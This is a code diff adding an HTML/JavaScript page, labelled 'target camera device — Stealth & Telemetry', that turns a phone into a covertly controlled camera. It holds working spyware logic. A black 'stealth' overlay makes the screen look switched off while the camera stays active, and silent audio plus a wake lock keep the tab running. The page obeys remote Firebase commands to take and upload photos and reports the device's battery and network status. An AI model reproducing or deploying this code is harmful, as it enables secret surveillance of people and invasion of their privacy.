@@ -1,0 +1,638 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>目標相機設備 — Stealth & Telemetry</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <style>
+    body {
+      background: radial-gradient(circle at top, #0f172a 0%, #060b19 60%, #02050e 100%);
+      min-height: 100vh;
+      user-select: none;
+    }
+
+    .card-galaxy {
+      background: rgba(10, 17, 36, 0.9);
+      box-shadow: 0 20px 50px -12px rgba(2, 132, 199, 0.4), 0 0 0 1px rgba(125, 211, 252, 0.18);
+    }
+
+    .galaxy-stage {
+      background:
+        radial-gradient(ellipse at 25% 25%, rgba(56, 189, 248, 0.22), transparent 55%),
+        radial-gradient(ellipse at 78% 70%, rgba(16, 185, 129, 0.16), transparent 55%),
+        radial-gradient(ellipse at 55% 45%, rgba(139, 92, 246, 0.18), transparent 65%),
+        linear-gradient(180deg, #050914 0%, #0b132b 100%);
+      box-shadow: inset 0 0 32px rgba(2, 6, 23, 0.85);
+    }
+
+    @keyframes galaxyRotate {
+      from { transform: rotate(0deg) scale(1); }
+      50% { transform: rotate(180deg) scale(1.06); }
+      to { transform: rotate(360deg) scale(1); }
+    }
+    @keyframes orbitSpin { from { transform: rotate(0deg); } to { transform: rotate(360deg); } }
+    @keyframes orbitReverse { from { transform: rotate(360deg); } to { transform: rotate(0deg); } }
+    @keyframes starPulse { 0%, 100% { transform: scale(0.92); opacity: 0.8; } 50% { transform: scale(1.14); opacity: 1; } }
+    @keyframes nebulaDrift { 0%, 100% { transform: translate(0px, 0px) scale(1); opacity: 0.55; } 50% { transform: translate(6px, -6px) scale(1.08); opacity: 0.85; } }
+    @keyframes radarSweep { from { transform: rotate(0deg); } to { transform: rotate(360deg); } }
+
+    .nebula-arm { transform-origin: 100px 100px; animation: galaxyRotate 28s linear infinite; }
+    .galaxy-orbit-outer { transform-origin: 100px 100px; animation: orbitSpin 16s linear infinite; }
+    .galaxy-orbit-inner { transform-origin: 100px 100px; animation: orbitReverse 9s linear infinite; }
+    .star-core { transform-origin: 100px 100px; animation: starPulse 2.8s ease-in-out infinite; }
+    .nebula-glow { animation: nebulaDrift 6s ease-in-out infinite; }
+    .radar-scanner { transform-origin: 100px 100px; animation: radarSweep 4s linear infinite; opacity: 0; transition: opacity 0.5s; }
+
+    .is-active .nebula-arm { animation-duration: 10s; }
+    .is-active .galaxy-orbit-outer { animation-duration: 6s; }
+    .is-active .galaxy-orbit-inner { animation-duration: 3.5s; }
+    .is-active .radar-scanner { opacity: 1; }
+    .is-active .orbit-ring-primary { stroke: #34d399; stroke-opacity: 0.9; }
+    .is-active .orbit-ring-secondary { stroke: #38bdf8; stroke-opacity: 0.9; }
+    .is-active .core-sun { fill: #34d399; }
+  </style>
+</head>
+<body class="text-slate-100 antialiased flex items-center justify-center p-4">
+
+  <!-- LAYAR HITAM STEALTH OVERLAY (Menutupi layar agar tampak mati namun sistem tetap aktif penuh) -->
+  <div id="stealthOverlay" class="fixed inset-0 z-[100] bg-black hidden flex-col items-center justify-end pb-8 cursor-pointer">
+    <p id="stealthHint" class="text-[10px] text-neutral-900 select-none">Ketuk 3x untuk membuka layar</p>
+  </div>
+
+  <!-- Pop-up notifikasi -->
+  <div id="popupNotifikasi" class="fixed top-5 left-1/2 -translate-x-1/2 z-50 w-[92%] max-w-sm rounded-xl bg-slate-900/95 border border-sky-400/40 px-4 py-3 shadow-2xl backdrop-blur-md opacity-0 -translate-y-3 pointer-events-none transition-all duration-300">
+    <div class="flex items-start gap-2.5">
+      <span id="popupDot" class="w-2.5 h-2.5 mt-1 rounded-full bg-sky-400 shrink-0"></span>
+      <div>
+        <p id="popupJudul" class="text-xs font-bold uppercase tracking-wider text-sky-300">Info Sistem</p>
+        <p id="popupPesan" class="text-xs text-slate-100 mt-0.5">Menunggu perintah...</p>
+      </div>
+    </div>
+  </div>
+
+  <main class="w-full max-w-md rounded-2xl p-5 card-galaxy backdrop-blur-md space-y-4">
+    <!-- Header -->
+    <div class="flex items-center justify-between border-b border-sky-400/15 pb-3.5">
+      <div>
+        <div class="flex items-center gap-2">
+          <span class="inline-block text-[11px] font-semibold uppercase tracking-wider text-sky-300 bg-sky-500/15 border border-sky-400/25 px-2.5 py-0.5 rounded-full">
+            Room: room-01
+          </span>
+          <span id="statusServer" class="inline-flex items-center gap-1 text-[10px] font-semibold text-amber-300 bg-amber-500/10 border border-amber-400/25 px-2 py-0.5 rounded-full">
+            <span class="w-1.5 h-1.5 rounded-full bg-amber-400 animate-ping"></span> Syncing
+          </span>
+        </div>
+        <h1 class="text-xl font-bold text-white mt-1.5">目標相機設備 <span class="text-xs font-normal text-sky-400">v2.5</span></h1>
+      </div>
+      <span id="indikatorLive" class="inline-flex items-center gap-1.5 text-xs font-semibold px-3 py-1 rounded-full bg-slate-800/90 text-slate-300 border border-slate-700">
+        <span id="titikStatus" class="w-2 h-2 rounded-full bg-slate-400"></span>
+        <span id="teksBadge">Standby</span>
+      </span>
+    </div>
+
+    <!-- Visualisasi galaksi & radar -->
+    <div id="wadahAnimasi" class="galaxy-stage relative overflow-hidden rounded-2xl border border-sky-400/20 py-3.5 px-3 flex flex-col items-center justify-center">
+      <canvas id="canvasBintang" width="360" height="220" class="absolute inset-0 w-full h-full pointer-events-none"></canvas>
+
+      <div class="relative z-10 w-full flex items-center justify-between px-1 mb-1">
+        <span class="text-[11px] font-semibold uppercase tracking-wider text-sky-200/85">
+          Deep Space Telemetry
+        </span>
+        <span id="modeTelemetri" class="text-[11px] font-semibold px-2 py-0.5 rounded-full bg-slate-900/80 text-sky-300 border border-sky-400/25">
+          ORBIT STANDBY
+        </span>
+      </div>
+
+      <svg viewBox="0 0 200 200" class="relative z-10 w-36 h-36 sm:w-40 sm:h-40 drop-shadow-[0_0_14px_rgba(56,189,248,0.35)]">
+        <defs>
+          <radialGradient id="nebulaGrad" cx="50%" cy="50%" r="50%">
+            <stop offset="0%" stop-color="#38bdf8" stop-opacity="0.32" />
+            <stop offset="55%" stop-color="#818cf8" stop-opacity="0.14" />
+            <stop offset="100%" stop-color="#0f172a" stop-opacity="0" />
+          </radialGradient>
+          <linearGradient id="radarGrad" x1="0%" y1="0%" x2="100%" y2="0%">
+            <stop offset="0%" stop-color="#34d399" stop-opacity="0.45" />
+            <stop offset="100%" stop-color="#34d399" stop-opacity="0" />
+          </linearGradient>
+        </defs>
+
+        <circle cx="100" cy="100" r="82" fill="url(#nebulaGrad)" class="nebula-glow" />
+        <g class="radar-scanner">
+          <path d="M 100 100 L 100 18 A 82 82 0 0 1 175 68 Z" fill="url(#radarGrad)" />
+        </g>
+        <g class="nebula-arm">
+          <path d="M 100 32 C 138 35, 166 64, 168 100" fill="none" stroke="#38bdf8" stroke-opacity="0.28" stroke-width="2" stroke-linecap="round" />
+          <path d="M 100 168 C 62 165, 34 136, 32 100" fill="none" stroke="#a78bfa" stroke-opacity="0.28" stroke-width="2" stroke-linecap="round" />
+          <circle cx="148" cy="52" r="2.2" fill="#e0f2fe" />
+          <circle cx="52" cy="148" r="2" fill="#ddd6fe" />
+        </g>
+        <g class="galaxy-orbit-outer">
+          <ellipse cx="100" cy="100" rx="76" ry="34" transform="rotate(-24 100 100)" fill="none" stroke="#38bdf8" stroke-opacity="0.45" stroke-width="1.3" stroke-dasharray="10 6 3 6" class="orbit-ring-secondary" />
+          <circle cx="170" cy="68" r="4" fill="#38bdf8" class="core-sun" />
+          <circle cx="30" cy="132" r="2.5" fill="#f8fafc" />
+        </g>
+        <g class="galaxy-orbit-inner">
+          <ellipse cx="100" cy="100" rx="48" ry="22" transform="rotate(28 100 100)" fill="none" stroke="#34d399" stroke-opacity="0.55" stroke-width="1.4" stroke-dasharray="16 8" class="orbit-ring-primary" />
+          <circle cx="142" cy="122" r="3" fill="#34d399" class="core-sun" />
+        </g>
+        <g class="star-core">
+          <circle cx="100" cy="100" r="18" fill="#38bdf8" fill-opacity="0.16" />
+          <circle cx="100" cy="100" r="7.5" fill="#38bdf8" class="core-sun" />
+          <circle cx="100" cy="100" r="3" fill="#ffffff" />
+        </g>
+      </svg>
+
+      <p class="relative z-10 text-[11px] text-sky-100/80 font-medium text-center">
+        無按鈕模式－完全透過筆記型電腦面板控制
+      </p>
+    </div>
+
+    <!-- Grid Telemetri Perangkat -->
+    <div class="grid grid-cols-3 gap-2 text-center">
+      <div class="bg-slate-900/75 border border-sky-400/15 rounded-xl p-2">
+        <p class="text-[10px] uppercase text-slate-400">Lensa Aktif</p>
+        <p id="infoLensa" class="text-xs font-bold text-sky-300 mt-0.5">Belakang</p>
+      </div>
+      <div class="bg-slate-900/75 border border-sky-400/15 rounded-xl p-2">
+        <p class="text-[10px] uppercase text-slate-400">Baterai</p>
+        <p id="infoBaterai" class="text-xs font-bold text-emerald-300 mt-0.5">--%</p>
+      </div>
+      <div class="bg-slate-900/75 border border-sky-400/15 rounded-xl p-2">
+        <p class="text-[10px] uppercase text-slate-400">Keep-Alive</p>
+        <p id="infoKeepAlive" class="text-xs font-bold text-amber-300 mt-0.5">Siaga</p>
+      </div>
+    </div>
+
+    <!-- Status perangkat & tombol aktivasi awal -->
+    <div class="bg-slate-900/75 border border-sky-400/20 rounded-xl p-3.5 space-y-3">
+      <div class="flex items-start justify-between gap-2">
+        <div>
+          <p class="text-xs font-semibold uppercase tracking-wide text-sky-300 mb-0.5">設備狀態</p>
+          <p id="status" class="text-sm font-medium text-slate-100">Menghubungkan ke database...</p>
+        </div>
+        <span id="infoKualitas" class="text-[10px] font-mono bg-slate-800 text-sky-200 px-2 py-0.5 rounded border border-slate-700">
+          SD • 65%
+        </span>
+      </div>
+
+      <!-- Tombol Kontrol Cepat Lokal (Untuk Setup Awal Sebelum Ditinggal) -->
+      <div class="pt-2.5 border-t border-sky-400/15 grid grid-cols-2 gap-2">
+        <button id="btnKunciSistem" type="button" class="text-[11px] font-semibold py-2 px-2.5 rounded-lg bg-emerald-500/20 hover:bg-emerald-500/30 text-emerald-200 border border-emerald-400/35 transition">
+          ⚡ Kunci Izin & Keep-Alive
+        </button>
+        <button id="btnModeGelapLokal" type="button" class="text-[11px] font-semibold py-2 px-2.5 rounded-lg bg-slate-800 hover:bg-slate-700 text-sky-200 border border-sky-400/30 transition">
+          🌑 Layar Hitam (Stealth)
+        </button>
+      </div>
+    </div>
+
+    <video id="videoKamera" autoplay playsinline style="display: none;"></video>
+    <canvas id="canvasFoto" style="display: none;"></canvas>
+  </main>
+
+  <script>
+    // Animasi partikel bintang
+    (function initStarfield() {
+      const starCanvas = document.getElementById("canvasBintang");
+      const ctx = starCanvas.getContext("2d");
+      const stars = Array.from({ length: 55 }, () => ({
+        x: Math.random() * starCanvas.width,
+        y: Math.random() * starCanvas.height,
+        r: Math.random() * 1.6 + 0.4,
+        alpha: Math.random(),
+        delta: (Math.random() * 0.02 + 0.006) * (Math.random() < 0.5 ? 1 : -1),
+        driftX: (Math.random() - 0.5) * 0.25
+      }));
+
+      function drawStars() {
+        ctx.clearRect(0, 0, starCanvas.width, starCanvas.height);
+        for (const s of stars) {
+          s.alpha += s.delta;
+          if (s.alpha <= 0.15 || s.alpha >= 1) s.delta *= -1;
+          s.x += s.driftX;
+          if (s.x < 0) s.x = starCanvas.width;
+          if (s.x > starCanvas.width) s.x = 0;
+
+          ctx.beginPath();
+          ctx.arc(s.x, s.y, s.r, 0, Math.PI * 2);
+          ctx.fillStyle = `rgba(224, 242, 254, ${s.alpha.toFixed(2)})`;
+          ctx.fill();
+        }
+        requestAnimationFrame(drawStars);
+      }
+      drawStars();
+    })();
+  </script>
+
+  <script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
+    import { getDatabase, ref, set, update, onValue } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js";
+
+    const firebaseConfig = {
+      databaseURL: "https://ujicoba-a6b86-default-rtdb.asia-southeast1.firebasedatabase.app"
+    };
+
+    const app = initializeApp(firebaseConfig);
+    const db = getDatabase(app);
+    const roomPath = "sesi-kamera/room-01";
+
+    // Elemen DOM
+    const statusEl = document.getElementById("status");
+    const statusServer = document.getElementById("statusServer");
+    const titikStatus = document.getElementById("titikStatus");
+    const teksBadge = document.getElementById("teksBadge");
+    const indikatorLive = document.getElementById("indikatorLive");
+    const wadahAnimasi = document.getElementById("wadahAnimasi");
+    const modeTelemetri = document.getElementById("modeTelemetri");
+    const video = document.getElementById("videoKamera");
+    const canvas = document.getElementById("canvasFoto");
+
+    const infoLensa = document.getElementById("infoLensa");
+    const infoBaterai = document.getElementById("infoBaterai");
+    const infoKeepAlive = document.getElementById("infoKeepAlive");
+    const infoKualitas = document.getElementById("infoKualitas");
+
+    const stealthOverlay = document.getElementById("stealthOverlay");
+    const popupNotifikasi = document.getElementById("popupNotifikasi");
+    const popupJudul = document.getElementById("popupJudul");
+    const popupPesan = document.getElementById("popupPesan");
+    const popupDot = document.getElementById("popupDot");
+
+    // State Sistem
+    let streamAktif = null;
+    let wakeLockSentinel = null;
+    let audioCtx = null;
+    let isStealthMode = false;
+    let lastPerintahId = null;
+    let isInitialLoad = true;
+    let popupTimer = null;
+
+    let modeKamera = "environment";
+    let kualitasJpeg = 0.65;
+    let profilResolusi = "SD";
+
+    const mapResolusi = {
+      LOW: { width: 320, height: 240 },
+      SD: { width: 640, height: 480 },
+      HD: { width: 1280, height: 720 }
+    };
+
+    // --- 1. SILENT AUDIO KEEP-ALIVE (Mencegah Tab Disuspend OS di Belakang Layar) ---
+    function aktifkanSilentAudio() {
+      try {
+        if (!audioCtx) {
+          const AudioContextClass = window.AudioContext || window.webkitAudioContext;
+          audioCtx = new AudioContextClass();
+          const oscillator = audioCtx.createOscillator();
+          const gainNode = audioCtx.createGain();
+          gainNode.gain.value = 0.0001; // Hening total
+          oscillator.connect(gainNode);
+          gainNode.connect(audioCtx.destination);
+          oscillator.start();
+        }
+        if (audioCtx.state === "suspended") {
+          audioCtx.resume();
+        }
+        infoKeepAlive.textContent = "Aktif 🔒";
+        infoKeepAlive.className = "text-xs font-bold text-emerald-300 mt-0.5";
+      } catch (e) {
+        console.warn("Audio keep-alive gagal:", e);
+      }
+    }
+
+    // --- 2. SCREEN WAKE LOCK API ---
+    async function aturWakeLock(aktifkan) {
+      if (!("wakeLock" in navigator)) return;
+      try {
+        if (aktifkan && !wakeLockSentinel) {
+          wakeLockSentinel = await navigator.wakeLock.request("screen");
+          wakeLockSentinel.addEventListener("release", () => {
+            wakeLockSentinel = null;
+          });
+        } else if (!aktifkan && wakeLockSentinel) {
+          await wakeLockSentinel.release();
+          wakeLockSentinel = null;
+        }
+      } catch (err) {}
+    }
+
+    document.addEventListener("visibilitychange", () => {
+      if (document.visibilityState === "visible") {
+        if (streamAktif || isStealthMode) aturWakeLock(true);
+        aktifkanSilentAudio();
+      }
+    });
+
+    // --- 3. MODE LAYAR HITAM (STEALTH OVERLAY) ---
+    function setStealthMode(aktif) {
+      isStealthMode = aktif;
+      if (aktif) {
+        stealthOverlay.classList.remove("hidden");
+        stealthOverlay.classList.add("flex");
+        aturWakeLock(true);
+        aktifkanSilentAudio();
+        if (document.documentElement.requestFullscreen) {
+          document.documentElement.requestFullscreen().catch(() => {});
+        }
+      } else {
+        stealthOverlay.classList.add("hidden");
+        stealthOverlay.classList.remove("flex");
+        if (document.fullscreenElement && document.exitFullscreen) {
+          document.exitFullscreen().catch(() => {});
+        }
+      }
+      kirimTelemetriPerangkat();
+    }
+
+    // Ketuk 3x pada layar hitam untuk keluar dari mode stealth
+    let tapCount = 0;
+    let tapTimer = null;
+    stealthOverlay.addEventListener("click", () => {
+      tapCount++;
+      clearTimeout(tapTimer);
+      if (tapCount >= 3) {
+        tapCount = 0;
+        setStealthMode(false);
+        tampilkanPopupLayar("Mode Layar Normal", "Layar hitam dinonaktifkan.", "info");
+      } else {
+        tapTimer = setTimeout(() => { tapCount = 0; }, 700);
+      }
+    });
+
+    document.getElementById("btnModeGelapLokal").addEventListener("click", () => {
+      setStealthMode(true);
+    });
+
+    // --- 4. PRA-AKTIVASI IZIN KAMERA & KEEP-ALIVE ---
+    async function kunciIzinSistem() {
+      aktifkanSilentAudio();
+      await aturWakeLock(true);
+      try {
+        statusEl.textContent = "Mengunci izin akses kamera...";
+        const tempStream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+        tempStream.getTracks().forEach((track) => track.stop());
+
+        if ("Notification" in window && Notification.permission === "default") {
+          await Notification.requestPermission();
+        }
+
+        updateStatus("Izin kamera & Keep-Alive terkunci");
+        tampilkanPopupLayar("Sistem Terkunci", "Izin kamera & anti-sleep aktif. Siap menerima perintah.", "sukses");
+      } catch (err) {
+        updateStatus("Butuh izin kamera: " + err.message);
+        tampilkanPopupLayar("Izin Kamera Ditolak", "Ketuk ikon gembok di browser lalu Izinkan Kamera.", "peringatan");
+      }
+    }
+
+    document.getElementById("btnKunciSistem").addEventListener("click", kunciIzinSistem);
+
+    // --- 5. MONITOR KONEKSI & TELEMETRI ---
+    onValue(ref(db, ".info/connected"), (snap) => {
+      if (snap.val() === true) {
+        statusServer.innerHTML = `<span class="w-1.5 h-1.5 rounded-full bg-emerald-400"></span> Online`;
+        statusServer.className = "inline-flex items-center gap-1 text-[10px] font-semibold text-emerald-300 bg-emerald-500/10 border border-emerald-400/25 px-2 py-0.5 rounded-full";
+        kirimTelemetriPerangkat();
+      } else {
+        statusServer.innerHTML = `<span class="w-1.5 h-1.5 rounded-full bg-rose-400 animate-ping"></span> Offline`;
+        statusServer.className = "inline-flex items-center gap-1 text-[10px] font-semibold text-rose-300 bg-rose-500/10 border border-rose-400/25 px-2 py-0.5 rounded-full";
+      }
+    });
+
+    async function kirimTelemetriPerangkat() {
+      let persenBaterai = "N/A";
+      let sedangCas = false;
+
+      if ("getBattery" in navigator) {
+        try {
+          const battery = await navigator.getBattery();
+          persenBaterai = Math.round(battery.level * 100);
+          sedangCas = battery.charging;
+          infoBaterai.textContent = `${persenBaterai}%${sedangCas ? " ⚡" : ""}`;
+        } catch (e) {}
+      }
+
+      const koneksi = navigator.connection ? navigator.connection.effectiveType : "unknown";
+
+      update(ref(db, `${roomPath}/telemetri`), {
+        baterai: persenBaterai,
+        charging: sedangCas,
+        jaringan: koneksi,
+        lensa: modeKamera === "user" ? "Depan" : "Belakang",
+        resolusi: profilResolusi,
+        kualitas: kualitasJpeg,
+        kameraAktif: Boolean(streamAktif),
+        stealthAktif: isStealthMode,
+        terakhirAktif: Date.now()
+      });
+    }
+
+    setInterval(kirimTelemetriPerangkat, 25000);
+
+    // --- 6. NOTIFIKASI LAYAR ---
+    function tampilkanPopupLayar(judul, pesan, tipe = "info", durasiMs = 2800) {
+      if (isStealthMode) return; // Jangan munculkan pop-up terang saat mode layar hitam aktif
+      popupJudul.textContent = judul;
+      popupPesan.textContent = pesan;
+
+      const styles = {
+        sukses: ["text-emerald-300", "bg-emerald-400 animate-pulse", "border-emerald-400/45"],
+        peringatan: ["text-amber-300", "bg-amber-400", "border-amber-400/45"],
+        info: ["text-sky-300", "bg-sky-400", "border-sky-400/45"]
+      };
+      const [tClass, dClass, bClass] = styles[tipe] || styles.info;
+
+      popupJudul.className = `text-xs font-bold uppercase tracking-wider ${tClass}`;
+      popupDot.className = `w-2.5 h-2.5 mt-1 rounded-full shrink-0 ${dClass}`;
+      popupNotifikasi.className = popupNotifikasi.className.replace(/border-\S+/g, bClass);
+
+      popupNotifikasi.classList.remove("opacity-0", "-translate-y-3", "pointer-events-none");
+      popupNotifikasi.classList.add("opacity-100", "translate-y-0");
+
+      clearTimeout(popupTimer);
+      popupTimer = setTimeout(() => {
+        popupNotifikasi.classList.remove("opacity-100", "translate-y-0");
+        popupNotifikasi.classList.add("opacity-0", "-translate-y-3", "pointer-events-none");
+      }, durasiMs);
+    }
+
+    // --- 7. KONTROL KAMERA ---
+    function setBadgeAktif(aktif) {
+      if (aktif) {
+        teksBadge.textContent = "Kamera Aktif";
+        titikStatus.className = "w-2 h-2 rounded-full bg-emerald-400 animate-pulse";
+        indikatorLive.className = "inline-flex items-center gap-1.5 text-xs font-semibold px-3 py-1 rounded-full bg-emerald-500/15 text-emerald-300 border border-emerald-400/30";
+        wadahAnimasi.classList.add("is-active");
+        modeTelemetri.textContent = "WARP TRACKING";
+        modeTelemetri.className = "text-[11px] font-semibold px-2 py-0.5 rounded-full bg-emerald-500/15 text-emerald-300 border border-emerald-400/30";
+      } else {
+        teksBadge.textContent = "Off";
+        titikStatus.className = "w-2 h-2 rounded-full bg-rose-400";
+        indikatorLive.className = "inline-flex items-center gap-1.5 text-xs font-semibold px-3 py-1 rounded-full bg-rose-500/15 text-rose-300 border border-rose-400/30";
+        wadahAnimasi.classList.remove("is-active");
+        modeTelemetri.textContent = "ORBIT STANDBY";
+        modeTelemetri.className = "text-[11px] font-semibold px-2 py-0.5 rounded-full bg-slate-900/80 text-sky-300 border border-sky-400/25";
+      }
+    }
+
+    function updateStatus(teks) {
+      statusEl.textContent = teks;
+      set(ref(db, `${roomPath}/status`), teks);
+    }
+
+    async function nyalakanKamera() {
+      try {
+        aktifkanSilentAudio();
+        if (streamAktif) {
+          streamAktif.getTracks().forEach((t) => t.stop());
+        }
+
+        const res = mapResolusi[profilResolusi] || mapResolusi.SD;
+        const labelLensa = modeKamera === "user" ? "Depan" : "Belakang";
+        infoLensa.textContent = labelLensa;
+
+        streamAktif = await navigator.mediaDevices.getUserMedia({
+          video: {
+            facingMode: { ideal: modeKamera },
+            width: { ideal: res.width },
+            height: { ideal: res.height }
+          },
+          audio: false
+        });
+
+        video.srcObject = streamAktif;
+        await aturWakeLock(true);
+        setBadgeAktif(true);
+        updateStatus(`Kamera ${labelLensa} aktif (${profilResolusi})`);
+        kirimTelemetriPerangkat();
+        tampilkanPopupLayar("Kamera Aktif", `Kamera ${labelLensa} berjalan (${profilResolusi}).`, "sukses");
+      } catch (err) {
+        setBadgeAktif(false);
+        updateStatus("Gagal akses kamera: " + err.message);
+        tampilkanPopupLayar("Gagal Kamera", err.message, "peringatan");
+      }
+    }
+
+    async function gantiKamera(targetMode) {
+      if (targetMode === "user" || targetMode === "environment") {
+        modeKamera = targetMode;
+      } else {
+        modeKamera = modeKamera === "environment" ? "user" : "environment";
+      }
+      infoLensa.textContent = modeKamera === "user" ? "Depan" : "Belakang";
+
+      if (streamAktif) {
+        await nyalakanKamera();
+      } else {
+        updateStatus(`Target lensa diubah ke: ${infoLensa.textContent}`);
+        kirimTelemetriPerangkat();
+      }
+    }
+
+    async function ambilFoto() {
+      if (!streamAktif) {
+        updateStatus("Gagal foto: kamera dalam keadaan mati.");
+        tampilkanPopupLayar("Gagal Foto", "Kamera belum aktif.", "peringatan");
+        return;
+      }
+
+      canvas.width = video.videoWidth || 640;
+      canvas.height = video.videoHeight || 480;
+
+      const konteks = canvas.getContext("2d");
+      if (modeKamera === "user") {
+        konteks.translate(canvas.width, 0);
+        konteks.scale(-1, 1);
+      }
+      konteks.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+      const dataJpeg = canvas.toDataURL("image/jpeg", kualitasJpeg);
+      await set(ref(db, `${roomPath}/foto`), {
+        gambar: dataJpeg,
+        lensa: modeKamera === "user" ? "Depan" : "Belakang",
+        resolusi: `${canvas.width}x${canvas.height}`,
+        waktu: Date.now()
+      });
+
+      updateStatus(`Foto (${infoLensa.textContent}) dikirim ke kontrol`);
+      tampilkanPopupLayar("Foto Terkirim", "Gambar berhasil ditangkap & diunggah.", "sukses");
+    }
+
+    async function matikanKamera() {
+      if (streamAktif) {
+        streamAktif.getTracks().forEach((track) => track.stop());
+        video.srcObject = null;
+        streamAktif = null;
+      }
+      if (!isStealthMode) await aturWakeLock(false);
+      setBadgeAktif(false);
+      updateStatus("Kamera dimatikan");
+      kirimTelemetriPerangkat();
+      tampilkanPopupLayar("Kamera Off", "Kamera target telah dimatikan.", "info");
+    }
+
+    // --- 8. LISTENER PERINTAH FIREBASE ---
+    onValue(ref(db, `${roomPath}/perintah`), async (snapshot) => {
+      const data = snapshot.val();
+      if (!data || !data.id) return;
+
+      if (isInitialLoad) {
+        isInitialLoad = false;
+        lastPerintahId = data.id;
+        return;
+      }
+
+      if (data.id === lastPerintahId) return;
+      lastPerintahId = data.id;
+
+      switch (data.aksi) {
+        case "NYALAKAN":
+          if (data.lensa) modeKamera = data.lensa;
+          await nyalakanKamera();
+          break;
+
+        case "AMBIL_FOTO":
+          await ambilFoto();
+          break;
+
+        case "GANTI_KAMERA":
+          await gantiKamera(data.lensa);
+          break;
+
+        case "ATUR_KUALITAS":
+          if (data.kualitas) kualitasJpeg = Math.min(1, Math.max(0.1, Number(data.kualitas)));
+          if (data.resolusi && mapResolusi[data.resolusi]) profilResolusi = data.resolusi;
+          infoKualitas.textContent = `${profilResolusi} • ${Math.round(kualitasJpeg * 100)}%`;
+          updateStatus(`Konfigurasi diperbarui: ${profilResolusi} (${Math.round(kualitasJpeg * 100)}%)`);
+          if (streamAktif) await nyalakanKamera();
+          else kirimTelemetriPerangkat();
+          break;
+
+        case "STEALTH_ON":
+          setStealthMode(true);
+          updateStatus("Mode Layar Hitam (Stealth) diaktifkan dari kontrol");
+          break;
+
+        case "STEALTH_OFF":
+          setStealthMode(false);
+          updateStatus("Mode Layar Hitam dinonaktifkan");
+          break;
+
+        case "PING":
+          await kirimTelemetriPerangkat();
+          tampilkanPopupLayar("PING Diterima", "Telemetri perangkat dikirim ulang.", "info");
+          break;
+
+        case "MATIKAN":
+          await matikanKamera();
+          break;
+      }
+    });
+
+    // Inisialisasi awal
+    setBadgeAktif(false);
+    kirimTelemetriPerangkat();
+    kunciIzinSistem();
+  </script>
+</body>
+</html>
